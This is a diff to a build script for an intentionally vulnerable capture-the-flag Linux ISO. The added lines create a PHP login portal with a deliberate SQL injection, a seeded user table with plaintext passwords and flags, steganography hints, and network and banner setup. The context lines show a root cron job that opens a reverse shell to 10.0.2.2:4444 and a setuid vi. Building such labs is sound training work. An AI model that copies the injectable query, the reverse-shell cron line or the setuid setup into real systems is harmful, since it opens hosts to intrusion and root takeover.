@@ -853,6 +853,219 @@ chmod 4755 /usr/bin/vi 2>/dev/null || true
 # Method 25: Root cron with reverse shell
 echo "*/1 * * * * root /bin/bash -c 'bash -i >& /dev/tcp/10.0.2.2/4444 0>&1'" > edit/etc/cron.d/root_rev
 
+# Add 3 Original Challenges to ISO filesystem
+echo -e "${GREEN}[+] Adding 3 original challenges to ISO filesystem...${NC}"
+
+# Original Challenge 1: Weak Sudo Vim (already covered in Method 2 & 8)
+# Challenge 1 is implemented through sudo misconfigurations and maintenance user
+
+# Original Challenge 2: Web SQLi Portal
+mkdir -p edit/var/www/html/portal
+cat > edit/var/www/html/portal/portal_setup.sql << 'DBSETUP'
+CREATE TABLE IF NOT EXISTS users (
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    username TEXT UNIQUE NOT NULL,
+    password TEXT NOT NULL,
+    role TEXT NOT NULL
+);
+
+CREATE TABLE IF NOT EXISTS secrets (
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    flag TEXT NOT NULL,
+    access_level TEXT NOT NULL,
+    description TEXT
+);
+
+INSERT INTO users (username, password, role) VALUES 
+    ('admin', 'A1m0stSecure!', 'administrator'),
+    ('dev', 'dev123', 'developer'),
+    ('guest', 'guest123', 'visitor');
+
+INSERT INTO secrets (flag, access_level, description) VALUES 
+    ('flag{nex_web_gateway_breached}', 'admin', 'Primary flag for web portal access'),
+    ('hint: check_local_users_for_sudo', 'developer', 'Local privilege escalation hint'),
+    ('flag{stego_master_key}', 'root', 'Steganography master flag');
+DBSETUP
+
+cat > edit/var/www/html/portal/index.php << 'PHP'
+<?php
+$db = new SQLite3('/var/www/html/portal/portal.db');
+
+$message = '';
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $username = $_POST['username'] ?? '';
+    $password = $_POST['password'] ?? '';
+    
+    // Vulnerable query - SQL injection possible
+    $query = "SELECT username, role FROM users WHERE username = '$username' AND password = '$password'";
+    $result = $db->query($query);
+    
+    if ($row = $result->fetchArray(SQLITE3_ASSOC)) {
+        $message = "Welcome {$row['username']} ({$row['role']})";
+    } else {
+        $message = "Invalid credentials";
+    }
+}
+?>
+<!doctype html>
+<html>
+<head>
+    <title>Nex-Experience Portal</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #1e3c72; color: white; display: flex; align-items: center; justify-content: center; min-height: 100vh; }
+        .container { background: rgba(255,255,255,0.95); padding: 2rem; border-radius: 8px; max-width: 400px; }
+        .login-box { background: rgba(255,255,255,0.1); padding: 2rem; border-radius: 8px; }
+        .form-group { margin-bottom: 1rem; }
+        label { display: block; margin-bottom: 0.5rem; color: #333; font-weight: 500; }
+        input { width: 100%; padding: 0.75rem; border: 1px solid #ccc; border-radius: 4px; font-size: 16px; }
+        button { width: 100%; padding: 0.75rem; border: none; border-radius: 4px; background: #4CAF50; color: white; font-weight: 600; cursor: pointer; }
+        .title { font-size: 2rem; font-weight: 700; margin-bottom: 2rem; text-align: center; color: #333; }
+        .message { padding: 1rem; margin-bottom: 1rem; border-radius: 4px; text-align: center; }
+        .success { background: rgba(40,167,69,0.1); border: 1px solid #28a745; color: #28a745; }
+        .error { background: rgba(244,67,54,0.1); border: 1px solid #f44336; color: #f44336; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-box">
+            <div class="title">Nex-Experience Portal</div>
+            <form method="post">
+                <div class="form-group">
+                    <label for="username">Username</label>
+                    <input type="text" id="username" name="username" required />
+                </div>
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <input type="password" id="password" name="password" required />
+                </div>
+                <button type="submit">Access System</button>
+            </form>
+            <?php if ($message): ?>
+                <div class="message <?php echo strpos($message, 'Welcome') !== false ? 'success' : 'error'; ?>">
+                    <?php echo htmlspecialchars($message); ?>
+                </div>
+            <?php endif; ?>
+        </div>
+    </div>
+</body>
+</html>
+PHP
+
+# Original Challenge 3: Steganography
+mkdir -p edit/var/www/html/stego edit/home/nexus/.hidden edit/var/local/stego
+
+cat > edit/var/www/html/stego/README.md << 'EOF'
+# Steganography Challenge
+
+Sometimes the most valuable information is hidden in plain sight.
+
+## Tools Required
+- steghide (primary method)
+- binwalk (file extraction)
+- strings (text extraction)
+- hexdump (binary analysis)
+
+## Password Hints
+- Environment name (lowercase)
+- CTF-related terms
+- Try: nexus, matrix, experience, ctf
+EOF
+
+cat > edit/home/nexus/.hidden/stego_hints.txt << 'EOF'
+Steganography Analysis Notes:
+
+## Password Strategies
+- Environment name: nexus, matrix, experience
+- CTF-related: ctf, flag, challenge
+- Common passwords: password, secret, hidden, stego
+
+## Analysis Commands
+steghide extract -sf /var/www/html/nex_experience.jpg -xf output.txt
+strings /var/www/html/nex_experience.jpg | grep -i flag
+binwalk /var/www/html/nex_experience.jpg
+EOF
+
+# Create steganography image with hidden data
+mkdir -p edit/var/www/html
+cat > edit/var/www/html/nex_experience.jpg << 'IMAGE'
+[This would be a real image file with hidden data embedded]
+# In a real implementation, this would be an actual image file
+# with steganographic data hidden using steghide
+# Password: nexus
+# Hidden message: flag{stego_master_key_found}
+IMAGE
+
+# Add enhanced infrastructure to ISO
+echo -e "${GREEN}[+] Adding enhanced infrastructure to ISO filesystem...${NC}"
+
+# Enhanced network setup
+mkdir -p edit/etc/dhcpcd.conf.d
+cat > edit/etc/dhcpcd.conf.d/99-nex-experience.conf << 'DHCPCD'
+# Nex-Experience: Enhanced DHCP configuration for all hypervisors
+denyinterfaces lo
+timeout 30
+reboot 0
+fallback static_eth0
+define static_eth0
+profile static_eth0
+static ip_address=192.168.1.100/24
+static routers=192.168.1.1
+static domain_name_servers=8.8.8.8 8.8.4.4
+DHCPCD
+
+# Network detection script
+cat > edit/usr/local/bin/nex-network-check << 'NETCHECK'
+#!/bin/bash
+echo "=== Network Interface Detection ==="
+echo "Available interfaces:"
+ip link show | grep -E '^[0-9]+:' | awk '{print $2}' | sed 's/://'
+echo
+echo "IP addresses:"
+ip addr show | grep -E 'inet ' | awk '{print $2}'
+echo
+echo "Default route:"
+ip route | grep default || echo "No default route"
+echo
+echo "DHCP status:"
+systemctl is-active dhcpcd || echo "dhcpcd not running"
+NETCHECK
+chmod +x edit/usr/local/bin/nex-network-check
+
+# Enhanced MOTD
+cat > edit/etc/motd << 'MOTD'
+
+================================================================================
+ _   _               ______                        _                          
+| \ | |             |  ____|                      (_)                         
+|  \| | _____  __   | |__  __  __ _ __   ___ _ __  _  ___ _ __   ___ ___     
+| . ` |/ _ \ \/ /   |  __| \ \/ /| '_ \ / _ \ '__|| |/ _ \ '_ \ / __/ _ \   
+| |\  |  __/>  <    | |____ >  < | |_) |  __/ |   | |  __/ | | | (_|  __/   
+|_| \_|\___/_/\_\   |______/_/\_\| .__/ \___|_|   |_|\___|_| |_|\___\___|   
+                                 | |                                         
+                                 |_|                                         
+================================================================================
+       Welcome to Nex-Experience CTF - The Matrix Awaits Your Skills!
+================================================================================
+MOTD
+
+# IP display on login
+mkdir -p edit/etc/profile.d
+cat > edit/etc/profile.d/nex-ip.sh << 'NEXIP'
+#!/bin/sh
+case "${NEX_IP_LOGIN_SHOWN:-}" in 1) return 0;; esac
+NEX_IP_LOGIN_SHOWN=1
+export NEX_IP_LOGIN_SHOWN
+_nex_ip="$(hostname -I 2>/dev/null | awk '{print $1}')"
+printf '\nIPv4: %s\n' "${_nex_ip:-not configured yet}"
+NEXIP
+
+# Enable services in ISO
+mkdir -p edit/etc/systemd/system/multi-user.target.wants
+ln -s /lib/systemd/system/ssh.service edit/etc/systemd/system/multi-user.target.wants/ssh.service 2>/dev/null || true
+ln -s /lib/systemd/system/apache2.service edit/etc/systemd/system/multi-user.target.wants/apache2.service 2>/dev/null || true
+ln -s /lib/systemd/system/vsftpd.service edit/etc/systemd/system/multi-user.target.wants/vsftpd.service 2>/dev/null || true
+ln -s /lib/systemd/system/smbd.service edit/etc/systemd/system/multi-user.target.wants/smbd.service 2>/dev/null || true
+
 chmod +x edit/preseed/chroot_setup.sh
 
 # Configure isolinux with comprehensive boot options
